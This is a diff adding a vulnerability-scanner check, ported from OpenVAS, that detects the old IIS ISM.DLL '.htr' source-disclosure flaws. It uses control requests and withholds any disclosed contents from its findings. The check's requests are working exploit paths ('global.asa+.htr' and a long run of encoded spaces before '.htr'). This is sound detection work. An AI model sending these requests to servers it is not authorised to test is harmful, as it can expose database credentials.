@@ -1,0 +1,264 @@
+# Microsoft IIS 4.0/5.0 — ISM.DLL ".htr" source fragment disclosure
+# (CVE-2000-0457 / MS00-031 and CVE-2000-0630 / MS00-044)
+#
+# Ported from OpenVAS/Greenbone NVT pre2008/iis_frag_disclosure.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.10680, GPL-2.0-only).
+#
+# IIS maps the .htr extension to ISM.DLL. A request for an existing file with
+# a ".htr" tail makes ISM.DLL strip the tail and return the file itself, minus
+# anything between "<%" and "%>" (SecurityFocus BID 1193 / 1488, CERT
+# VU#28565). global.asa keeps its code in <SCRIPT RUNAT=Server> blocks, so its
+# source (often database connection strings) comes back whole, while a direct
+# GET /global.asa is always refused by IIS (HTTP 500.15).
+#   CVE-2000-0457  global.asa + ~230 × "%20" + ".htr"   (MS00-031)
+#   CVE-2000-0630  global.asa + "+.htr"                 (MS00-044)
+#
+# The NASL follows the redirect of "/" to the default application, requests
+# <dir>global.asa+.htr and reports a 200 containing "RUNAT", or merely a 401
+# or 403 on that request. Deviations (stronger):
+#  - the 401/403 branches are dropped: an access-denied reply proves nothing
+#    was disclosed (any server protecting the directory answers so);
+#  - the proof is a <SCRIPT|OBJECT … RUNAT=Server> element in a 200 reply,
+#    and two controls must stay clean: a direct GET of the same global.asa
+#    (a server that serves the file as plain text is not this flaw) and the
+#    same ".htr" request on a global.asa under a missing directory (a
+#    honeypot answering every ".htr" request);
+#  - both the application directory from the "/" redirect and the site root
+#    are probed (the NASL probes only one of them);
+#  - the MS00-031 variant (CVE-2000-0457) is tested too, before the "+.htr"
+#    one, and reported as its own finding. ISM.DLL answers that variant only
+#    until it has served one .htr request, so a miss there proves nothing.
+#  - no Server-banner gate: a reverse proxy may rewrite the header, and the
+#    ISM.DLL tail handling plus the controls are specific enough.
+# global.asa may hold passwords: the reply never reaches the finding — the
+# match runs on a fixed verdict string and the evidence gives only a length.
+#
+# CVSS: NVD has only CVSS v2 scores for these CVEs (CVE-2000-0457 7.5,
+# CVE-2000-0630 5.0); each finding carries the score of the CVE it proves.
+uid: 36071f47-0e90-40ce-afe9-07556245e8a0
+name: "Microsoft IIS .htr source fragment disclosure (CVE-2000-0457, CVE-2000-0630)"
+description: |
+  Checks whether a Microsoft IIS 4.0 or 5.0 server discloses the source of
+  its server-side files through ISM.DLL, the handler of .htr requests. The
+  test follows the redirect of the home page to the default application,
+  then, in that directory and in the site root, requests global.asa with a
+  ".htr" tail in the two forms ISM.DLL mishandles: a long run of encoded
+  spaces before ".htr" (fixed by MS00-031) and "+.htr" (fixed by MS00-044).
+  The server is reported when such a request returns global.asa's
+  server-side script (a <SCRIPT RUNAT=Server> or <OBJECT RUNAT=Server>
+  element) while a direct request for the same global.asa does not, and the
+  same ".htr" request for a global.asa in a non-existent directory returns
+  nothing of the kind. Each form is reported with its own CVE. The disclosed
+  source is not copied into the finding, as it often holds database
+  passwords. Only read-only GET requests are sent.
+cves: [CVE-2000-0457, CVE-2000-0630]
+cvss: 7.5
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [iis, microsoft, ism-dll, htr, source-disclosure, ms00-031, ms00-044, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2000-0457"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2000-0630"
+  - "https://learn.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-031"
+  - "https://learn.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-044"
+  - "https://www.kb.cert.org/vuls/id/28565"
+
+steps:
+  - id: init-root
+    action: set_var
+    var_name: root_r
+    var_value: {status: 0, headers: {}}
+
+  - id: init-found-spaces
+    action: set_var
+    var_name: found_sp
+    var_value: false
+
+  # Home page: IIS answers 302 with the default application's page when the
+  # site's home lives in an application directory.
+  - id: home
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 10
+    store_as: root_r
+
+  # Directory of the redirect target: path part of Location, cut after its
+  # last "/". "/" when there is no usable redirect.
+  - id: app-dir
+    action: script
+    code: |
+      let base = "/";
+      if root_r.status >= 301 && root_r.status <= 303 && "location" in root_r.headers {
+        let loc = root_r.headers["location"];
+        if type_of(loc) == "string" {
+          let p = ereg_replace(`^[A-Za-z][A-Za-z0-9+.-]*://[^/]*`, "", loc);
+          p = ereg_replace(`[?#].*$`, "", p);
+          p = ereg_replace(`[^/]*$`, "", p);
+          if ereg(`^/[A-Za-z0-9._~!$&'()*,;=:@%/-]*$`, p) && !ereg(`(^|/)\.\.?(/|$)`, p) {
+            base = p;
+          }
+        }
+      }
+      base
+    store_as: app_dir
+
+  - id: init-pass
+    action: set_var
+    var_name: sp_r
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["app", "root"]
+      var: pass
+
+  - id: init-plus
+    action: set_var
+    var_name: pl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-direct
+    action: set_var
+    var_name: dc_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl-spaces
+    action: set_var
+    var_name: c1_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl-plus
+    action: set_var
+    var_name: c2_r
+    var_value: {status: 0, body: ""}
+
+  # "" = nothing to probe on this pass (root already probed as the app dir).
+  - id: dir
+    action: script
+    code: |
+      if pass == "app" { app_dir } else if app_dir == "/" { "" } else { "/" }
+    store_as: dir
+
+  - id: spaces-tail
+    action: script
+    code: 'crap(690, "%20") + ".htr"'   # 230 × "%20"
+    store_as: sp_tail
+
+  # MS00-031 form first: ISM.DLL honours it only until it has served one .htr
+  # request.
+  - id: probe-spaces
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}global.asa{{sp_tail}}"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 10
+    condition: 'dir != "" && found_sp == false'
+    store_as: sp_r
+
+  - id: probe-plus
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}global.asa+.htr"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 10
+    condition: 'dir != ""'
+    store_as: pl_r
+
+  # Control 1: the file itself must not be served as plain text.
+  - id: direct
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}global.asa"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 10
+    condition: 'dir != "" && (sp_r.status == 200 || pl_r.status == 200)'
+    store_as: dc_r
+
+  # Controls 2/3: same request on a global.asa under a missing directory.
+  - id: ctl-spaces
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}noctis-absent-{{oob_token}}/global.asa{{sp_tail}}"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 10
+    condition: 'dir != "" && sp_r.status == 200'
+    store_as: c1_r
+
+  - id: ctl-plus
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}noctis-absent-{{oob_token}}/global.asa+.htr"
+    follow_redirects: false
+    tls_insecure: true
+    timeout_secs: 10
+    condition: 'dir != "" && pl_r.status == 200'
+    store_as: c2_r
+
+  # Fixed verdict strings: the disclosed source never reaches the finding.
+  - id: verdict
+    action: script
+    code: |
+      let re = `(?i)<\s*(?:script|object)\b[^>]*\brunat\s*=\s*["']?server\b`;
+      let has = |r| type_of(r.body) == "string" && ereg(re, r.body);
+      let direct_clean = dc_r.status != 0 && !has.call(dc_r);
+      let sp = sp_r.status == 200 && has.call(sp_r) && direct_clean
+               && c1_r.status != 0 && !has.call(c1_r);
+      let pl = pl_r.status == 200 && has.call(pl_r) && direct_clean
+               && c2_r.status != 0 && !has.call(c2_r);
+      #{
+        sp: if sp { "IIS_HTR_SPACES" } else { "" },
+        pl: if pl { "IIS_HTR_PLUS" } else { "" },
+        sp_len: if sp { strlen(sp_r.body) } else { 0 },
+        pl_len: if pl { strlen(pl_r.body) } else { 0 }
+      }
+    store_as: verdict
+
+  - id: report-spaces
+    action: match
+    source: verdict.sp
+    pattern: '^IIS_HTR_SPACES$'
+    on_match:
+      set_vars:
+        found_sp: true
+      finding:
+        title: "Microsoft IIS .htr file fragment reading (MS00-031) — CVE-2000-0457"
+        description: "ISM.DLL returned the source of global.asa when the file name was followed by a long run of encoded spaces and a \".htr\" extension, while IIS refuses a direct request for the same file. Any server-side file whose name is known (.asa, .asp, .inc, .ini) can be read the same way, including the database connection strings and passwords they often hold (CVE-2000-0457, fixed by MS00-031)."
+        remediation: "Install MS00-031 and MS00-044 (or a later IIS cumulative update), or remove the .htr script mapping (ISM.DLL) from every web site, as Microsoft recommends; upgrade to a supported IIS version."
+        cves: [CVE-2000-0457]
+        cvss: 7.5
+        severity: high
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "global.asa + 230 × %20 + .htr returned HTTP 200 with {{verdict.sp_len}} bytes of global.asa server-side script (<SCRIPT|OBJECT RUNAT=Server>, contents withheld); a direct GET of global.asa returned HTTP {{dc_r.status}} without it, and the same request under a missing directory returned HTTP {{c1_r.status}} without it. Directory: {{dir}}"
+
+  - id: report-plus
+    action: match
+    source: verdict.pl
+    pattern: '^IIS_HTR_PLUS$'
+    on_match:
+      finding:
+        title: "Microsoft IIS +.htr source fragment disclosure (MS00-044) — CVE-2000-0630"
+        description: "ISM.DLL returned the source of global.asa for a request ending in \"global.asa+.htr\", while IIS refuses a direct request for the same file. Any server-side file whose name is known (.asa, .asp, .inc, .ini) can be read the same way up to its first \"<%\" delimiter, including the database connection strings and passwords they often hold (CVE-2000-0630, fixed by MS00-044)."
+        remediation: "Install MS00-044 (or a later IIS cumulative update), or remove the .htr script mapping (ISM.DLL) from every web site, as Microsoft recommends; upgrade to a supported IIS version."
+        cves: [CVE-2000-0630]
+        cvss: 5.0
+        severity: medium
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET global.asa+.htr returned HTTP 200 with {{verdict.pl_len}} bytes of global.asa server-side script (<SCRIPT|OBJECT RUNAT=Server>, contents withheld); a direct GET of global.asa returned HTTP {{dc_r.status}} without it, and the same request under a missing directory returned HTTP {{c2_r.status}} without it. Directory: {{dir}}"
+      stop: true
